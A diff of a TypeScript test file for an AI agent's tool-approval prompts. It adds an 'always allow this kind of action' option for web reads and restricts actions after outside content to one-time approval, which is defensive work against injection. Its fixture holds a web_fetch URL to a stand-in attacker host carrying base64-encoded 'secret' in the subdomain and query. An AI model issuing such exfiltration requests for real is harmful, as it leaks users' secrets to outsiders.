@@ -3545,9 +3545,11 @@ describe("outbound destinations", () => {
       text: "Review before web_fetch → attacker.test",
       detail: "url: https://c2vjcmv0.attacker.test/?q=c2VjcmV0",
       site: "attacker.test",
+      // Koala fork, caso d991b41d (21/11/2026): every web read also offers its kind of action.
       actions: [
         { id: "allow", label: "Allow once" },
         { id: "always", label: "Always allow attacker.test" },
+        { id: "always_kind", label: "Always allow this kind of action" },
         { id: "deny", label: "Deny" },
       ],
     });
@@ -3670,8 +3672,14 @@ describe("outbound destinations", () => {
     expect(reviewMock).toHaveBeenCalledTimes(1);
     expect(f.execute).not.toHaveBeenCalled();
     expect(isApprovalPausedResult(f.results[1])).toBe(true);
+    // Koala fork, caso d991b41d (21/11/2026): after outside content of the turn an action other
+    // than a plain web read offers only «Solo questa volta», with the reason.
     expect(pausedCard(f)).toMatchObject({
-      actions: expect.arrayContaining([{ id: "always", label: "Always allow this tool" }]),
+      actions: [
+        { id: "allow", label: "Allow once" },
+        { id: "deny", label: "Deny" },
+      ],
+      koalaOnceReason: "outside",
     });
   });
 
